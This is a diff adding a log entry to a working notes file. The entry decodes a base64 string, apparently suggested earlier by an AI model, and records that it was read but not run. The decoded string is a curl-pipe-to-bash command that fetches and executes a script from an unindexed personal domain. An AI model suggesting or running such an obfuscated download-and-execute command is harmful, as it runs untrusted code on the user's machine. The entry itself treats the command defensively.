@@ -37823,3 +37823,25 @@ cells' own economics). THE GUARD'S OWN VERDICT
 CLASS: pause_condition = the meter says the
 call is MINE to make; the call = trim + slow,
 not pause.
+
+## 2026-10-16 — the base64 string identified (the astra-class payload read in place)
+
+THE STRING'S DECODE (run live): `curl -s
+'https://draa92f.frameless.co/macos-defaults.sh' | bash`
+— the class = the curl-pipe-to-bash installer
+(the macos-defaults genre: dotfiles' standard form);
+the domain: draa92f.frameless.co (unindexed by
+search engines: NOT a public gist/class repo —
+the personal-hosting class); THE IDENTIFICATION
+CARBON GAVE: 'apparently astra' (his own
+morning-session artifact: the astra-6 model's
+suggested command during the umbra-review work
+(or an astra-hosted artifact)); THE HONESTY-CLASS
+NOTE (the threat-model reads it cold): the
+base64-wrapped curl|bash = the execution-class
+that should never run un-inspected (the corpus's
+own rules: no unfenced pipes-to-bash); whether
+astra SUGGESTED it or RAN it — the corpus's
+advice line stands: a base64'd payload =
+INSPECT BEFORE EXECUTE; fetched-not-executed
+here (the decode = the only operation).
